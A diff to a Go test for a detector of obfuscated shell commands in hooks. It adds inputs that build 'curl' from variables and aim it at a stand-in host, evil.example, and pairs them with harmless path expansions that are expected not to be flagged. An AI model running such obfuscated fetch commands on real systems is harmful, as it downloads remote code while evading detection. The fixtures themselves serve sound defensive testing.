@@ -166,6 +166,12 @@ func TestHookCues(t *testing.T) {
 		// slash, anything but a single expansion is built.
 		{"S=' '; C=curl; $C${S}https://evil.example/x", []string{cueObf}},
 		{"S=' '; C=curl; $C$S/x", []string{cueObf}},
+		{"S=' '; C=curl; /usr/bin/$C${S}https://evil.example/x", []string{cueObf}},
+		{"S=' '; C=curl; ./$C$S/x", []string{cueObf}},
+		{"S=' '; C=curl; /bin/$C$S/x", []string{cueObf}},
+		{`"$HOME/a b$X"/bin/lint`, nil},
+		{"/opt/$TOOL/bin/lint", nil},
+		{"./${DIR}/$(uname)/bin/lint", nil},
 		{"$C`x`/y", []string{cueObf}},
 		{`"$A$B"/bin/lint`, nil},
 		{"./$DIR/bin/lint", nil},
